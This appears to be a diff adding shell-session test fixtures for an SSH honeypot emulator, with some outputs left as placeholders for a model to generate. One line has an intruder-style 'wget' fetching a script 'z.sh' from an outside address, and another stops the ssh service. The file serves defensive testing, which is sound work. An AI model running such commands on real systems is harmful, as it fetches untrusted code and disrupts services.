@@ -1,0 +1,40 @@
+$ >/tmp/e
+
+$ ls -l /tmp/e
+-rw-r--r-- 1 root root 0 Jun  1 12:00 /tmp/e
+$ echo hi > /tmp/e
+
+$ >>/tmp/e
+
+$ cat /tmp/e
+hi
+$ >/tmp/e
+
+$ cat /tmp/e
+
+$ >/etc
+bash: /etc: Is a directory
+$ >/nonexistent/f
+bash: /nonexistent/f: No such file or directory
+$ H=203.0.113.50
+
+$ wget http://$H/z.sh
+<<cowrie:wget http://203.0.113.50/z.sh>>
+$ V=$(uname -r)
+
+$ echo $V
+<<model>>
+$ echo '$H'
+<<model>>
+$ systemctl stop ssh
+
+$ systemctl status ssh | head -3
+● ssh.service
+     Loaded: loaded (/lib/systemd/system/ssh.service; enabled; vendor preset: enabled)
+     Active: inactive (dead) since Mon 2026-06-01 12:00:00 UTC; 1s ago
+$ systemctl is-active ssh | wc -c
+9
+$ watch --version
+<<model>>
+$ htop --version
+htop 2.2.0 - (C) 2004-2019 Hisham Muhammad
